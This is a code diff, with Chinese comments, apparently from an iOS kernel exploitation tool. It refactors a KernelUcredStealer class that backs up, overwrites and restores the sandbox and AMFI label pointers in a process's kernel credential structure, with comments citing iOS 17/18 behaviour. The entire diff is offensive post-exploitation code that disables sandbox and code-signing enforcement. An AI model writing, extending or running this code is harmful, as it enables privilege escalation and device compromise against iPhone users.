@@ -51,6 +51,43 @@ bool WriteUcredIdFields(const kernel::KernelStructAccessor& acc, uint64_t ucred,
     return ok;
 }
 
+// ---- 第 46 轮：cr_label 两个 perpolicy 指针（sandbox / amfi）的共享骨架 ----
+//   BackupLabel / PatchLabel / RestoreLabel 三处 accessor 分支原先各自写 2 行同名
+//   getter/setter 调用，本轮收口成「字段表 + 读/写两个循环」：
+//     BackupLabelFields : 读 2 个字段到 io[0..1]（读成功才覆盖，失败保留传入原值），返回成功个数
+//     WriteLabelFields  : 写 2 个字段 in[0..1]（2 个 setter 全都会尝试写），全部成功才 true
+struct UcredLabelField {
+    bool (kernel::KernelStructAccessor::*get)(uint64_t, uint64_t*) const;
+    bool (kernel::KernelStructAccessor::*set)(uint64_t, uint64_t) const;
+};
+
+const UcredLabelField kUcredLabelFields[2] = {
+    { &kernel::KernelStructAccessor::UcredLabelSandbox, &kernel::KernelStructAccessor::SetLabelSandbox },
+    { &kernel::KernelStructAccessor::UcredLabelAMFI,    &kernel::KernelStructAccessor::SetLabelAMFI    },
+};
+
+int BackupLabelFields(const kernel::KernelStructAccessor& acc, uint64_t ucred, uint64_t io[2]) {
+    if (ucred == 0) return 0;
+    int n = 0;
+    for (int i = 0; i < 2; i++) {
+        uint64_t v = 0;
+        if ((acc.*(kUcredLabelFields[i].get))(ucred, &v)) {
+            io[i] = v;
+            n++;
+        }
+    }
+    return n;
+}
+
+bool WriteLabelFields(const kernel::KernelStructAccessor& acc, uint64_t ucred, const uint64_t in[2]) {
+    if (ucred == 0) return false;
+    bool ok = true;
+    for (int i = 0; i < 2; i++) {
+        ok = (acc.*(kUcredLabelFields[i].set))(ucred, in[i]) && ok;
+    }
+    return ok;
+}
+
 } // namespace
 
 // iOS 17/18 行为分支（样本 libuiopsersvc: :2204 / :2186 / :2206）
@@ -334,12 +371,11 @@ void KernelUcredStealer::BackupLabel(kernel::IKernelMemory* km,
     //   （偏移 0 = 未解析 → 不发读请求，label_backed_ 保持 false）
     if (use_accessor_) {
         kernel::KernelStructAccessor acc(km, offsets);
-        uint64_t sbx = 0, amfi = 0;
-        bool ok_s = acc.UcredLabelSandbox(ucred, &sbx);
-        bool ok_a = acc.UcredLabelAMFI(ucred, &amfi);
-        if (ok_s) orig_label_sandbox_ = sbx;
-        if (ok_a) orig_label_amfi_ = amfi;
-        label_backed_ = ok_s || ok_a;
+        uint64_t labels[2] = {orig_label_sandbox_, orig_label_amfi_};
+        int n = BackupLabelFields(acc, ucred, labels);
+        orig_label_sandbox_ = labels[0];
+        orig_label_amfi_ = labels[1];
+        label_backed_ = n > 0;
         printf("[+] Backed up label (accessor): sandbox=0x%llx amfi=0x%llx%s\n",
                orig_label_sandbox_, orig_label_amfi_,
                label_backed_ ? "" : " (unresolved, nothing backed)");
@@ -363,9 +399,8 @@ void KernelUcredStealer::PatchLabel(kernel::IKernelMemory* km,
     //   （偏移 0 → WriteU64 早退，不下发写请求）
     if (use_accessor_) {
         kernel::KernelStructAccessor acc(km, offsets);
-        bool ok = true;
-        ok = acc.SetLabelSandbox(ucred, sandbox_label) && ok;
-        ok = acc.SetLabelAMFI(ucred, amfi_label) && ok;
+        const uint64_t labels[2] = {sandbox_label, amfi_label};
+        bool ok = WriteLabelFields(acc, ucred, labels);
         printf(ok ? "[+] label patched (accessor): sandbox=0x%llx amfi=0x%llx\n"
                   : "[-] label patch incomplete (accessor: offset unresolved)\n",
                sandbox_label, amfi_label);
@@ -389,9 +424,8 @@ void KernelUcredStealer::RestoreLabel(kernel::IKernelMemory* km,
     // 第 33 轮：默认经 KernelStructAccessor::SetLabelSandbox / SetLabelAMFI
     if (use_accessor_) {
         kernel::KernelStructAccessor acc(km, offsets);
-        bool ok = true;
-        ok = acc.SetLabelSandbox(ucred, orig_label_sandbox_) && ok;
-        ok = acc.SetLabelAMFI(ucred, orig_label_amfi_) && ok;
+        const uint64_t labels[2] = {orig_label_sandbox_, orig_label_amfi_};
+        bool ok = WriteLabelFields(acc, ucred, labels);
         printf(ok ? "[+] label restored (accessor)\n"
                   : "[-] label restore incomplete (accessor: offset unresolved)\n");
         return;
